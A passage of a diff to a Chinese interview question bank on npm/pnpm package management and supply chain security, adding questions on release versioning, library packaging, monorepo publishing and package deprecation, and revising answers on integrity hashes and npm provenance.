@@ -1,6 +1,6 @@
 # 包管理与供应链安全面试题
 
-> 本题库共收录 **88** 道面试题（基础 24 / 进阶 24 / 深入 21 / 架构 19）。
+> 本题库共收录 **93** 道面试题（基础 26 / 进阶 27 / 深入 21 / 架构 19）。
 > 本文件收录包管理（Package Management）与供应链安全（Supply Chain Security）相关面试题，目标题量 30 道。
 > 题型覆盖：概念题、代码分析题、场景设计题、系统设计题、工程化题、安全题、性能优化题、综合开放题。
 > 难度覆盖：基础、进阶、深入、架构。
@@ -15,7 +15,7 @@
 
 ---
 
-## 基础题（8 道）{#basic}
+## 基础题（10 道）{#basic}
 
 <a id="FB-23-CO-B-001"></a>
 ### FB-23-CO-B-001：npm、yarn 与 pnpm 的核心区别是什么？
@@ -592,7 +592,133 @@ npm audit --json               # 输出 JSON，便于 CI 集成
 
 ---
 
-## 进阶题（8 道）{#advanced}
+<a id="FB-23-SD-B-002"></a>
+### FB-23-SD-B-002：设计团队内部 npm 包的发布流程与版本策略
+
+**题型**：系统设计题
+**难度**：🟢 基础
+**岗位层级**：初级 / 高级
+**面试知识域**：23 包管理与供应链安全
+**标签**：npm 发布、SemVer、changesets、dist-tag、CI/CD
+**出现频率**：高频
+**预计回答时长**：8-15 分钟
+
+**题目描述**：
+团队要维护一个内部 UI 组件库并发布到私有 registry，供 30+ 项目使用。请设计发布流程与版本策略，覆盖：版本号规则、分支与发布触发、变更日志生成、预发布与回滚。
+
+**参考答案**：
+
+1. **版本策略（SemVer）**：breaking 升 major、新增能力升 minor、修复升 patch；预发布用 `1.2.0-beta.1`，通过 dist-tag 管理通道：`latest`（默认）、`beta`（试用）、必要时 `next`。下游用 `^` 范围引用，只有 minor/patch 会被自动升级，breaking 必须显式升版本。
+
+2. **分支模型**：`main` 受保护，功能分支提 PR，CI 通过 + CR 后合入；发布只允许 CI 执行，禁止开发者本地 `npm publish`。
+
+3. **变更管理（changesets）**：每个有用户影响的 PR 必须附带 `.changeset` 文件，声明 bump 级别与中文/英文说明；发布时由 CI 自动汇总多个 changeset、统一升级版本号并生成 CHANGELOG，避免人工写版本号与遗漏变更说明。
+
+4. **发布流水线**：`lint → test → build → npm version → npm publish（带 --provenance 与 2FA）→ git tag → 内部通知`，任一步失败即终止且不产生半成品状态。
+
+5. **回滚策略**：发现问题优先发 patch 修复；需要立即止血时用 `npm dist-tag` 把 `latest` 指回上一个稳定版本 + `npm deprecate` 问题版本并附说明。**不 unpublish**——72 小时窗口限制之外无法执行，且会打碎下游 lockfile 与企业代理缓存中已固化的版本。
+
+**评分维度**：
+- SemVer 与 dist-tag 通道设计（30%）
+- changesets 自动化版本与 CHANGELOG（25%）
+- 发布只能走 CI 的纪律与流水线设计（25%）
+- 回滚手段正确（dist-tag 回指而非 unpublish）（20%）
+
+**常见错误**：
+- 开发者本地手动 `npm publish`，跳过 CI 测试与构建，发布内容不可追溯，出问题无法复现发布现场。
+- 出问题直接 `npm unpublish`，下游 lockfile 里固化的版本号解析不到包，所有重装依赖的项目 CI 全红。
+- 破坏性改动只升 minor，下游 `^` 范围依赖自动升级后生产环境直接崩溃，破坏 SemVer 契约。
+
+**延伸追问**：
+- 如果候选人答对了，可追问：如何在发布前自动检测本次改动是否包含 breaking change（API 快照对比、类型 diff）？
+- 如果候选人答错了，可引导：`latest` dist-tag 和版本号是什么关系？为什么回滚改 tag 比改版本号快？
+
+**相关题目**：
+- [FB-23-CO-B-003 SemVer 版本号规则是什么](#FB-23-CO-B-003)
+- [FB-23-CO-B-004 什么是 lockfile？为什么需要它](#FB-23-CO-B-004)
+
+**参考资源**：
+- [changesets 官方文档](https://github.com/changesets/changesets)
+- [npm Docs - dist-tag](https://docs.npmjs.com/cli/v10/commands/npm-dist-tag)
+
+**口头回答版**：
+> 版本策略走 SemVer：breaking 升 major，功能升 minor，修复升 patch，预发布用 beta 通道的 dist-tag 隔离。流程上每个 PR 带 changeset 声明变更级别，发布时 CI 自动汇总升版本、生成 CHANGELOG、publish 并打 tag，禁止本地手动发布。回滚分两层：能等就发 patch 修复，要立刻止血就把 latest tag 指回旧版本并 deprecate 问题版本，绝对不用 unpublish，那会把下游 lockfile 全部打碎。
+---
+
+<a id="FB-23-SD-B-003"></a>
+### FB-23-SD-B-003：设计公司内部工具函数库的打包与发布方案
+
+**题型**：系统设计题
+**难度**：🟢 基础
+**岗位层级**：初级 / 高级
+**面试知识域**：23 包管理与供应链安全
+**标签**：npm 发布、ESM、CJS、tree-shaking、exports
+**出现频率**：高频
+**预计回答时长**：8-15 分钟
+
+**题目描述**：
+设计一个公司通用工具函数库（日期、格式化、校验等约 80 个函数）的打包与发布方案。要求：同时支持 ESM 与 CJS 消费方、支持 tree-shaking、提供 TypeScript 类型、发布内容最小化。
+
+**参考答案**：
+
+1. **双格式产物**：ESM（`dist/esm/*.mjs`）+ CJS（`dist/cjs/*.cjs`），用 `exports` 字段声明条件入口：
+
+```json
+{
+  "name": "@company/utils",
+  "type": "module",
+  "main": "./dist/cjs/index.cjs",
+  "module": "./dist/esm/index.mjs",
+  "types": "./dist/types/index.d.ts",
+  "exports": {
+    ".": {
+      "types": "./dist/types/index.d.ts",
+      "import": "./dist/esm/index.mjs",
+      "require": "./dist/cjs/index.cjs"
+    }
+  },
+  "sideEffects": false,
+  "files": ["dist"]
+}
+```
+
+2. **tree-shaking 友好**：源码按函数拆模块（一个函数一个文件），入口只做 re-export；产物**保留模块粒度不做单文件 bundle**；`sideEffects: false` 告诉 bundler 安全摇树。工具函数库恰好适合纯函数无副作用的假设。
+
+3. **类型声明**：`tsc --emitDeclarationOnly` 输出 `.d.ts` 到 `dist/types`，`exports` 里 `types` 条件必须放在最前。
+
+4. **依赖处理**：运行时依赖（如 dayjs）声明进 `dependencies` 由消费方安装，不打进产物；构建用 tsup 或 rollup，库自身的 TS/构建工具在 `devDependencies`。
+
+5. **发布前校验**：`files` 白名单只发 `dist`；用 `publint` + `@arethetypeswrong/cli`（attw）校验 exports 与类型在各种解析模式下都能正确解析；`prepublishOnly` 钩子强制跑完整构建与测试。
+
+**评分维度**：
+- exports 条件入口配置正确（types 优先、import/require 分离）（30%）
+- tree-shaking 友好的产物组织（25%）
+- 类型声明生成与挂载（20%）
+- files 白名单与发布前校验（15%）
+- 依赖声明不 bundle（10%）
+
+**常见错误**：
+- 把 80 个函数打成一个 `index.js` 大 bundle，业务只用一个 `debounce` 也要引入整库，tree-shaking 完全失效。
+- `exports` 只配了 ESM 入口，老的 webpack 4 或纯 CJS Node 项目 `require` 时直接报 `ERR_PACKAGE_PATH_NOT_EXPORTED`。
+- 没配 `files` 字段，把 `src`、测试用例、CI 配置、README 截图全部发布到 registry，包体积翻十倍。
+
+**延伸追问**：
+- 如果候选人答对了，可追问：要不要给每个函数单独发子路径导出（`@company/utils/debounce`）？利弊是什么？
+- 如果候选人答错了，可引导：`"type": "module"` 声明后，`.js` 后缀的 CJS 文件会被怎么解析？为什么 CJS 产物要用 `.cjs` 后缀？
+
+**相关题目**：
+- [FB-23-CO-A-015 tree-shaking 是什么？sideEffects 字段如何影响它](#FB-23-CO-A-015)
+- [FB-23-CO-B-002 dependencies、devDependencies 与 peerDependencies 有什么区别](#FB-23-CO-B-002)
+
+**参考资源**：
+- [Node.js - Package entry points (exports)](https://nodejs.org/api/packages.html#package-entry-points)
+- [publint](https://publint.dev/)
+
+**口头回答版**：
+> 产物出双格式：ESM 放 dist/esm，CJS 放 dist/cjs，用 exports 字段的条件入口分流，types 条件放最前面。源码一个函数一个文件，入口只做 re-export，不打成单文件 bundle，再配 sideEffects: false，tree-shaking 就能按函数粒度摇。类型用 tsc 单独生成 d.ts。运行时依赖走 dependencies 不打包，发布用 files 白名单只发 dist，发布前跑 publint 和 attw 校验各种解析模式下入口都能通。
+---
+
+## 进阶题（11 道）{#advanced}
 
 <a id="FB-23-CO-A-009"></a>
 ### FB-23-CO-A-009：包管理器的依赖解析算法与 deduplication 机制是怎样的？
@@ -1392,6 +1518,180 @@ jobs:
 > CI 里缓存依赖通常是把包管理器的缓存目录作为 cache，key 用 lockfile 的哈希。这样 lockfile 没变就可以复用缓存，lockfile 变了就重新下载。CI 安装时要用 frozen-lockfile，严格按 lockfile 装，不自动升级。比如 GitHub Actions 里 setup-node 支持 cache: 'pnpm'。要注意不要以 package.json 做 key，因为 package.json 没改 lockfile 也可能变；也不要在 CI 里用 npm install，会把 lockfile 改掉。安全更新要走 PR，定期 audit fix。
 
 
+---
+
+<a id="FB-23-SD-A-002"></a>
+### FB-23-SD-A-002：设计 React 组件库的按需加载与产物方案
+
+**题型**：系统设计题
+**难度**：🟡 进阶
+**岗位层级**：高级
+**面试知识域**：23 包管理与供应链安全
+**标签**：组件库、按需加载、sideEffects、peerDependencies、样式隔离
+**出现频率**：高频
+**预计回答时长**：15-20 分钟
+
+**题目描述**：
+设计一个 React 组件库（50+ 组件）的发布产物方案，要求：业务方按需加载（未用到的组件不进 bundle）、样式不污染宿主项目、支持主题定制、宿主项目的 React 版本不与组件库冲突。
+
+**参考答案**：
+
+1. **产物结构——组件粒度**：每个组件一个目录，ESM 保留模块拆分：
+
+```text
+dist/
+  es/
+    button/index.js
+    button/style/index.js
+    table/index.js
+  lib/            # CJS 镜像
+```
+
+入口 `es/index.js` 只做全量 re-export；`sideEffects` 配置为 `["*.css", "*/style/*"]`，**显式标记样式文件有副作用**，其余模块允许摇树，未引用组件的 JS 被安全剔除。
+
+2. **React 依赖隔离**：`react`、`react-dom` 声明为 `peerDependencies`（范围放宽到 `>=16.8` 或 `^17 || ^18`），绝不进 `dependencies`——否则宿主项目会装出两份 React，hooks 直接报 "Invalid hook call"。
+
+3. **样式方案**：CSS-in-JS（编译期提取）或 CSS Modules + 统一类名前缀（`.cu-button`）；主题用 **CSS 变量**承载，宿主覆盖 `:root` 变量即换肤，无需重新编译组件库；避免全局标签选择器和无作用域类名。
+
+4. **兼容老环境**：对不支持 tree-shaking 的消费方，提供 `babel-plugin-import` 类插件或文档指引按子路径引入（`@company/ui/es/button`）。
+
+5. **类型与周边**：d.ts 随组件目录分发，props 类型单独导出；每个组件入口附带 `style` 子路径，支持"JS 按需、CSS 全量引入"与"JS+CSS 都按需"两种模式。
+
+**评分维度**：
+- 组件粒度产物 + sideEffects 精细配置（30%）
+- peerDependencies 隔离宿主 React（25%）
+- 样式隔离与 CSS 变量主题方案（25%）
+- 老环境按需加载的兼容手段（10%）
+- 类型分发（10%）
+
+**常见错误**：
+- 把 `react` 写进 `dependencies`，宿主项目 node_modules 里出现两份 React，一渲染就报 "Invalid hook call"，排查半天才发现是依赖分身。
+- 图省事配 `sideEffects: false` 一刀切，组件的 CSS 文件被当成无副作用模块摇掉，页面所有样式丢失。
+- 组件样式用全局类名（`.button`、`.title`）且无前缀，和宿主项目的样式互相覆盖，谁后加载谁生效。
+
+**延伸追问**：
+- 如果候选人答对了，可追问：CSS-in-JS 运行时方案对宿主性能有什么影响？编译期提取（如 vanilla-extract）解决了什么？
+- 如果候选人答错了，可引导：`sideEffects` 配错时，为什么本地开发样式正常、生产构建样式全丢（开发模式不做 tree-shaking）？
+
+**相关题目**：
+- [FB-23-SD-A-001 在组件库/插件平台中，如何设计 peerDependencies 机制以避免多版本 React/Vue 冲突](#FB-23-SD-A-001)
+- [FB-23-CO-A-015 tree-shaking 是什么？sideEffects 字段如何影响它](#FB-23-CO-A-015)
+
+**参考资源**：
+- [webpack - tree shaking / sideEffects](https://webpack.js.org/guides/tree-shaking/)
+- [npm Docs - peerDependencies](https://docs.npmjs.com/cli/v10/configuring-npm/package-json#peerdependencies)
+
+**口头回答版**：
+> 产物按组件拆目录，ESM 保留模块粒度，sideEffects 里显式把 CSS 和 style 目录标为有副作用，其余模块才能安全摇树，实现按需加载。react 和 react-dom 必须放 peerDependencies，进 dependencies 会让宿主装出两份 React，hooks 直接炸。样式用 CSS Modules 加统一前缀做隔离，主题用 CSS 变量，宿主覆盖变量就换肤。老环境提供 babel-plugin-import 或子路径引入做兜底。常见的坑是 sideEffects 一刀切把 CSS 摇掉，还有全局无前缀类名污染宿主。
+---
+
+<a id="FB-23-SD-A-003"></a>
+### FB-23-SD-A-003：设计 pnpm Monorepo 多包的版本联动与发布编排方案
+
+**题型**：系统设计题
+**难度**：🟡 进阶
+**岗位层级**：高级
+**面试知识域**：23 包管理与供应链安全
+**标签**：monorepo、pnpm workspace、changesets、拓扑排序、发布编排
+**出现频率**：高频
+**预计回答时长**：15-20 分钟
+
+**题目描述**：
+pnpm monorepo 内有 10 个包：`utils → hooks → components → app` 形成依赖链，另有若干独立工具包。请设计版本策略与发布编排：哪些包独立版本、哪些联动、如何只发布变更的包、发布顺序如何保证安全。
+
+**参考答案**：
+
+1. **版本策略分层**：
+   - 强耦合的套件包（`hooks`、`components` 等同节奏演进的）可用固定版本（fixed），一次发布同升版本。
+   - 独立工具包用独立版本（independent），各自演进，避免改一个工具函数全库发版。
+   - 包间依赖统一用 `workspace:*` / `workspace:^` 协议声明，本地开发始终解析到工作区源码，发布时由工具替换为真实版本号。
+
+2. **变更检测与级联**：changesets 基于 git 差异收集每个变更包的 bump 级别声明；发布计算时自动**级联**——`utils` 升 patch，依赖它的 `hooks`、`components` 自动补 patch bump 并更新依赖范围，保证下游拿到修复。
+
+3. **拓扑序发布**：按依赖图拓扑排序（utils → hooks → components），`pnpm -r publish` 天然按拓扑执行；应用层 `app` 不发布（只消费），用 `workspace:*` 引用。
+
+4. **只发变更包**：`pnpm publish -r --filter` 配合 changesets 计算的变更集，跳过版本未变化的包；CI 中先 `changeset version` 生成版本 PR，合并后触发发布工作流。
+
+5. **防错与恢复**：发布前按拓扑序全量构建验证（上游包先构建，下游引用其产物类型）；发布过程记录已完成清单，单包失败可从断点重试；registry 侧禁止同版本覆盖发布（`--no-git-checks` 之外的防护靠 CI 独占发布权限）。
+
+**评分维度**：
+- 固定/独立版本的选型依据（25%）
+- workspace 协议与发布时版本替换（25%）
+- 级联 bump 与拓扑序发布（30%）
+- 断点恢复与发布权限收敛（20%）
+
+**常见错误**：
+- 所有包强制统一版本号，改一行工具函数 10 个包全部发新版，下游项目每天被升级 PR 轰炸，最终没人敢升。
+- 不按拓扑序发布：`components` 先发布且引用了 `utils` 尚未发布的新 API，用户安装后运行时直接报模块不存在。
+- 本地联调靠手动 `npm link` 或写死 `file:../utils`，提交时忘记换回 `workspace:` 协议，发布后消费方解析到一个不存在的本地路径。
+
+**延伸追问**：
+- 如果候选人答对了，可追问：monorepo 里某个包要被外部项目单独使用，发布策略要做什么调整？
+- 如果候选人答错了，可引导：changesets 级联 bump 时，如果 `utils` 升了 major，`components` 只声明 `workspace:^`，会发生什么？
+
+**相关题目**：
+- [FB-23-EN-A-011 Monorepo 中的 workspace 如何设计](#FB-23-EN-A-011)
+- [FB-23-CO-A-019 什么是 npm 的 resolutions / overrides](#FB-23-CO-A-019)
+
+**参考资源**：
+- [pnpm - workspace 协议](https://pnpm.io/zh/workspaces)
+- [changesets - 固定与独立版本](https://github.com/changesets/changesets/blob/main/docs/fixed-packages.md)
+
+**口头回答版**：
+> 版本策略分两层：同节奏演进的套件包用固定版本，独立工具包用独立版本，别改一行代码全库发版。包间依赖统一写 workspace 协议，本地解析到源码，发布时自动替换成真实版本号。变更用 changesets 收集，utils 升了版本会自动给依赖它的 hooks、components 级联补 bump。发布按依赖图拓扑排序，utils 先 components 后，CI 用 filter 只发变更的包。防错上发布权限收敛到 CI，全量构建先行，单包失败支持断点重试。最常见的坑是手动 npm link 联调完忘了换回 workspace 协议。
+---
+
+<a id="FB-23-SD-A-004"></a>
+### FB-23-SD-A-004：设计内部 npm 包的弃用与平滑迁移方案
+
+**题型**：系统设计题
+**难度**：🟡 进阶
+**岗位层级**：高级
+**面试知识域**：23 包管理与供应链安全
+**标签**：npm deprecate、codemod、依赖治理、迁移、ESLint
+**出现频率**：中频
+**预计回答时长**：15-20 分钟
+
+**题目描述**：
+公司内部的 `legacy-utils` 包要废弃，由新的 `@company/utils` 替代，目前 30+ 项目依赖它。请设计平滑弃用与迁移方案：如何通知使用方、如何降低迁移成本、如何防止新代码继续引用、如何确认迁移收尾。
+
+**参考答案**：
+
+1. **正式标记弃用**：对 `legacy-utils` 所有版本执行 `npm deprecate legacy-utils@'*' '迁移说明与新包链接'`，任何项目 install 时终端都会打印警告；包 README、内部文档站同步标注"已废弃 + 迁移指南"。
+
+2. **提供兼容层降低门槛**：新包提供 `legacy` 兼容导出（对旧 API 做 re-export 或薄封装），项目第一步只需全局替换包名即可跑起来，之后再逐模块切换到新 API——把"一步到位"拆成两个低风险步骤。
+
+3. **自动化迁移**：用 jscodeshift 写 codemod，批量替换 `import` 路径与签名变化不大的 API 调用；对无法自动迁移的 API 在 codemod 报告里列出清单，人工兜底。
+
+4. **防止回流**：在所有项目共享的 ESLint 配置中加 `no-restricted-imports`，import `legacy-utils` 直接报错（存量文件可先设 warn 配豁免清单，限期清零）；CI 增加依赖扫描，新 PR 引入 legacy 包直接失败。
+
+5. **推进与收尾**：按团队排期迁移，内部治理看板追踪各项目剩余引用数；引用清零后对 `legacy-utils` 最后一个版本保留 deprecate 状态——**不 unpublish、不删包**，老项目的 lockfile 仍需要它能被安装；源码仓库归档为只读，文档保留迁移说明。
+
+**评分维度**：
+- deprecate + 文档的正式通知机制（20%）
+- 兼容层 + codemod 的低成本迁移路径（30%）
+- ESLint/CI 防止新代码回流（25%）
+- 收尾策略正确（不 unpublish，老 lockfile 可安装）（25%）
+
+**常见错误**：
+- 直接在私有 registry 删除或 unpublish 旧包，老项目任何一次全新 `install`（新同事入职、CI 缓存失效）都直接失败。
+- 只发一封邮件/一条群消息通知，没有任何技术手段拦截，新项目继续引用 legacy 包，迁移永远收不了尾。
+- 新旧包 API 差异大却不提供 codemod 和兼容层，30 个项目全靠人肉对照文档改，迁移周期拖到无限期。
+
+**延伸追问**：
+- 如果候选人答对了，可追问：如果有项目因为历史原因永远无法迁移，治理策略上怎么办（豁免清单 + 定期评审 + 冻结版本风险告知）？
+- 如果候选人答错了，可引导：`npm deprecate` 和 `npm unpublish` 对下游已固化 lockfile 的项目分别有什么影响？
+
+**相关题目**：
+- [FB-23-CO-A-017 如何评估是否引入一个新的 npm 包](#FB-23-CO-A-017)
+- [FB-23-CP-A-001 前端多团队如何建立依赖治理体系](#FB-23-CP-A-001)
+
+**参考资源**：
+- [npm Docs - npm deprecate](https://docs.npmjs.com/cli/v10/commands/npm-deprecate)
+- [jscodeshift](https://github.com/facebook/jscodeshift)
+
+**口头回答版**：
+> 第一步正式标记：对所有版本 npm deprecate 并写明迁移指引，install 时每个项目都能看到警告。第二步降门槛：新包提供 legacy 兼容导出，项目先换包名跑起来，再逐步换新 API；签名变化不大的部分用 jscodeshift 写 codemod 自动改。第三步防回流：共享 ESLint 配置加 no-restricted-imports，CI 扫描新 PR 引入 legacy 包直接打回。最后治理看板追踪剩余引用，清零后保留 deprecate 状态但绝不 unpublish，因为老项目的 lockfile 还要能装。
 ---
 
 ## 深入题（7 道）{#proficient}
@@ -3048,33 +3348,34 @@ CI/CD 构建
 
 **参考答案**：
 
+核心一句话：版本号解决"选哪个版本"的语义问题，内容哈希（integrity）解决"拿到的内容是不是被篡改过"的真实性问题，lockfile 是两者之间的可信映射表。
+
 ### 版本号与内容哈希的分工
 
-- **版本号（SemVer）**：解决“人类/工程语义”问题，告诉包管理器需要哪个兼容范围。`package.json` 和 lockfile 中主要用版本号描述依赖约束。
-- **内容哈希（integrity）**：解决“文件真实性”问题，由 tarball 的 SHA-512/SHA-1 计算得出。只要文件内容变一个字节，哈希就会变化。
+- 版本号（SemVer）：`package.json` 中的 `^4.17.0` 这类范围表达兼容性意图，解析阶段由它决定安装哪个版本。
+- 内容哈希（integrity）：发布时 registry 对 tarball 计算 SHA-512（SRI 格式 `sha512-...`），首次安装写入 lockfile；此后每次安装重新计算下载内容的哈希并与 lockfile 比对。文件内容变一个字节，哈希就完全不同。
 
-### 协同定位流程
+### 协同定位流程（以 pnpm 为例）
 
-以 pnpm 为例：
+1. 解析 `package.json` 的范围声明与 `pnpm-lock.yaml`，得到锁定版本（如 `lodash@4.17.21`）。
+2. lockfile 的 `packages` 段记录了该版本的 `resolution.integrity`（tarball 哈希）与下载地址。
+3. pnpm 的全局 store 是内容寻址的：包解压后的**每个文件以自身内容哈希作为文件名**存储（形如 `store/files/ab/abcd...`），两个版本之间未变化的文件天然共享，这是 pnpm 省磁盘的根源。
+4. 安装时先按哈希查 store：命中则直接创建 hard link 到 `node_modules/.pnpm`，完全不下载；未命中则从 registry 下载 tarball，计算哈希与 lockfile 中的 integrity 比对，一致才写入 store 并链接。
 
-1. 解析 `package.json` 与 `pnpm-lock.yaml`，得到包名和预期版本（如 `lodash@4.17.21`）。
-2. lockfile 中已记录该版本的 `resolution` 与 `integrity`（例如 `sha512-v2kDEe57lecTulaDIuNTPy3Ry4gLGJ6Z1O3vE1krgXZNrsQ+LFTGHVxVjcXPs17LhbZVGedAJv8XZ1tvj5FvSg==`）。
-3. 包管理器先到全局 store（默认 `~/.local/share/pnpm/store`）按 **内容哈希** 查找该 tarball 是否已存在；存在则通过 hard link 复用，不再下载。
-4. 若 store 中没有，则从 registry 下载 tarball，计算本地哈希并与 lockfile 中的 `integrity` 比对，一致才写入 store 与 node_modules。
+npm 的本地缓存同理：`~/.npm/_cacache` 基于 cacache 实现，以 integrity 为 key 存储 tarball，属于典型的 content-addressable cache。
 
-### 重新发布同一版本的异常检测
+### 同版本被覆盖重发时的异常检测
 
-registry 理论上禁止覆盖已发布版本，但某些私有 registry 或误操作可能发生。content-addressable store 的校验机制会发现：
-
-- 下载到的 tarball 哈希与 lockfile 中记录的不一致；
-- 包管理器会抛出 `EINTEGRITY` 错误，提示内容被篡改或重新发布；
-- 这强制团队重新确认版本来源，避免静默引入不同代码。
+- npm 官方 registry 禁止同版本覆盖发布（unpublish 也有 72 小时限制），但私有 registry、误操作或攻击者控制 registry 时仍可能发生。
+- 覆盖后 tarball 内容变化 → 哈希变化 → 与 lockfile 中 integrity 不一致 → 安装直接抛 `EINTEGRITY` 错误中断，而不是静默装上不同的代码。
+- 注意盲区：如果删掉 lockfile 整体重装，新的 integrity 会被无感知地接受。所以 lockfile 必须提交 Git，且 PR 中要 review lockfile diff 里的 `resolved`/`integrity` 变化。
 
 ### 最佳实践
 
-- lockfile 必须提交 Git，作为“版本号 → 内容哈希”的唯一可信映射。
-- CI 使用 `--frozen-lockfile`，防止安装过程中解析到新内容。
-- 私有 registry 应开启不可变存储（immutable storage），禁止覆盖已发布版本。
+- lockfile 提交 Git，CI 使用 `--frozen-lockfile`，把 lockfile 当作"版本号 → 内容哈希"的唯一可信映射。
+- 私有 registry 开启不可变存储，禁止覆盖已发布版本。
+- 切换镜像源时不要让工具静默重写 lockfile 中的 resolved/integrity，需人工确认。
+
 
 **评分维度**：
 - 能区分版本号与内容哈希的职责（35%）
@@ -3083,10 +3384,12 @@ registry 理论上禁止覆盖已发布版本，但某些私有 registry 或误�
 - 能给出 lockfile 与 CI 最佳实践（10%）
 
 **常见错误**：
-- 认为版本号本身就足以保证文件内容一致，忽略 integrity 校验。
-- 把 content-addressable store 等同于普通缓存，没理解“按内容寻址”的含义。
-- 不清楚 lockfile 中 integrity 字段的实际作用。
-- 认为同一版本被重新发布是正常行为，不需要报警。
+
+- 认为"版本号唯一即内容唯一"：同一版本号在私有 registry 上可被覆盖重发，只有 integrity 比对能发现内容变化。
+- 把 pnpm store 理解成"按 包名@版本 建目录存压缩包"：实际是文件级内容寻址，同包不同版本间未变化的文件只存一份。
+- 遇到 `EINTEGRITY` 报错就删 lockfile 重装了事，不追查到底是本地缓存污染、镜像回源错误还是 registry 被篡改。
+- 认为 integrity 只是缓存命中用的 key、属于性能优化，忽视它作为供应链安全校验的语义。
+
 
 **延伸追问**：
 - 如果 store 中已存在某个哈希文件，pnpm 如何确保项目内安装的是该版本的正确文件？
@@ -3121,17 +3424,17 @@ npm 自 2023 年起支持 **provenance**，允许通过 Sigstore 公开证明“
 
 **参考答案**：
 
-### 发布侧配置
+核心思路：发布侧在受支持的 CI 中用 `--provenance` 签发 Sigstore 证明，消费侧用 `npm audit signatures` 验证，lockfile 负责"装了什么"、provenance 负责"谁在哪个 CI 上构建的"，两者互补而不是替代。
 
-在 GitHub Actions 中发布带 provenance 的 pnpm 包，需满足：
+### 发布侧配置（pnpm + GitHub Actions）
 
-- 使用 npm >= 9.5.0 或 pnpm >= 8.4.0。
-- 仓库为 public，或 npm 已开启 private package provenance。
-- CI 工作流必须具有 `id-token: write` 权限，用于向 Sigstore 请求 OIDC token。
+前置条件：
 
-示例 workflow：
+- pnpm ≥ 8.4（或 npm ≥ 9.5），支持 `publish --provenance`。
+- 工作流必须声明 `id-token: write` 权限，用于向 Sigstore Fulcio 申请基于 OIDC 身份的短期证书。
+- 公共包 + 公共仓库可直接使用；私有包要在 npm 公共 registry 上生成可公开验证的 provenance 需 npm 付费计划支持，否则应自建 Sigstore 实例（私有 Fulcio/Rekor）。
 
-~~~yaml
+```yaml
 name: Publish
 on:
   push:
@@ -3144,39 +3447,36 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - uses: pnpm/action-setup@v2
+      - uses: pnpm/action-setup@v4
       - uses: actions/setup-node@v4
         with:
           node-version: 20
           registry-url: https://registry.npmjs.org
       - run: pnpm install --frozen-lockfile
-      - run: pnpm publish --access public --provenance
+      - run: pnpm publish --access public --provenance --no-git-checks
         env:
           NODE_AUTH_TOKEN: ${{ secrets.NPM_TOKEN }}
-~~~
+```
 
-发布后，npm package 页面会展示 “Published with provenance” 徽章，并提供 Sigstore 链接。
+也可以在 `package.json` 中固定开启：`"publishConfig": { "provenance": true }`。发布后 npm 包页面会出现 "Published with provenance" 徽章，链接到 Rekor 透明日志中的构建证明（commit SHA、工作流文件、runner 环境）。
 
 ### 消费侧验证
 
-- `npm audit signatures`：验证包的发布签名与 provenance attestation 是否有效。
-- registry API：`https://registry.npmjs.org/{pkg}/{version}` 返回的 JSON 中 `dist.attestations` 字段包含 provenance 信息。
-- 企业内网可搭建 Sigstore 镜像或私有 Fulcio/Rekor 实例，验证内部包。
+- `npm audit signatures`：批量校验已安装依赖的 registry 签名与 provenance attestation。
+- registry API：`GET https://registry.npmjs.org/{pkg}` 返回的 `dist.attestations` 字段包含 provenance 的 Sigstore bundle URL。
+- 企业内部可部署私有 Sigstore 实例或在校验服务中固化可信身份（组织、仓库、工作流路径），防止"同名工作流伪造"。
 
-### lockfile 与 provenance 联动
+### lockfile 与 provenance 的联动
 
-- `pnpm-lock.yaml` 记录每个包的 `resolution`、`integrity` 与 registry URL，是“安装了什么”的静态证据。
-- provenance 是“谁构建/发布的”动态证据。
-- 团队应在 CI 中同时校验：
-  1. `pnpm install --frozen-lockfile` 保证 lockfile 一致；
-  2. `npm audit signatures` 或 `pnpm audit` 验证来源签名；
-  3. 关键依赖只允许来自有 provenance 的版本，减少被恶意替换的风险。
+- `pnpm-lock.yaml` 是静态证据：锁定版本、resolved URL、integrity，保证"每次装的内容一致"。
+- provenance 是动态证据：证明"这个版本是从哪个 commit、哪个 CI 工作流构建发布的"。
+- lockfile 本身不记录 provenance，落地时要靠 CI 把两者串起来：安装阶段 `--frozen-lockfile` + integrity 校验保证内容一致；审计阶段用 `npm audit signatures` 验证关键依赖来源；生成 SBOM 时把 provenance URL 一并记录，供法务/安全团队事后追溯。
 
-### 最佳实践
+### 注意事项
 
-- 公共包优先发布带 provenance 的版本。
-- 内部私有 registry 参考 npm provenance 规范，要求 CI 提供 OIDC 证明。
-- 在 SBOM 中记录每个依赖的 provenance URL，便于法务/安全团队审计。
+- provenance 证明的是"来源可信的构建过程"，不证明代码本身无恶意——源码被投毒后走正规 CI 发布，provenance 依然是绿的。
+- 本地执行 `publish --provenance` 无法生成证明：OIDC 身份只能由受支持的 CI 环境（GitHub/GitLab Actions）签发。
+
 
 **评分维度**：
 - 能说明 pnpm + GitHub Actions 发布 provenance 的必要条件与配置（35%）
@@ -3185,10 +3485,12 @@ jobs:
 - 能给出企业级审计建议（10%）
 
 **常见错误**：
-- 以为 provenance 可以替代 lockfile，忽视两者的互补性。
-- 在 CI 中忘记开启 `id-token: write` 导致 provenance 生成失败。
-- 认为 provenance 只适用于公共包，不了解 private provenance 的适用条件。
-- 没有将签名验证纳入日常 CI，只在出事后才查。
+
+- 工作流忘记声明 `id-token: write`，发布时 provenance 生成失败还以为是 token 权限问题。
+- 在本地机器上跑 `pnpm publish --provenance`，不理解 provenance 必须由 CI 的 OIDC 身份签发。
+- 认为有了 provenance 就可以不做 lockfile/integrity 校验：前者证明来源，后者保证内容，缺一个环节都不完整。
+- 把"带 provenance 徽章"当成"代码安全"：它只覆盖发布渠道，不覆盖源码本身被污染的情况。
+
 
 **延伸追问**：
 - 如果某个依赖没有 provenance，团队应如何评估是否允许使用？
@@ -3223,54 +3525,49 @@ jobs:
 
 **参考答案**：
 
+排查主线：先用数据定位慢在哪个阶段（解析、下载、链接、脚本），再针对版本分裂做收敛；多数"解析变慢"的根因是 peer 组合膨胀与版本碎片，而不是网络。
+
 ### 定位工具与命令
 
-- `pnpm why <pkg>`：查看某个包被哪些依赖引入、分别是什么版本。
-- `pnpm list --depth=10`：输出完整依赖树，定位重复版本。
-- `pnpm install --reporter=append-only`：查看解析耗时分布。
-- `.pnpm-debug.log` / `pnpm-lock.yaml`：分析 lockfile 中同一包出现次数。
-- 自定义脚本扫描 lockfile，统计每个包的不同版本数量，找出“版本爆炸”节点。
+- `pnpm install --reporter=ndjson`：输出结构化日志，统计各阶段耗时，区分解析慢还是下载慢。
+- `pnpm why <pkg>`：查看某个包被谁引入、分别是什么版本范围。
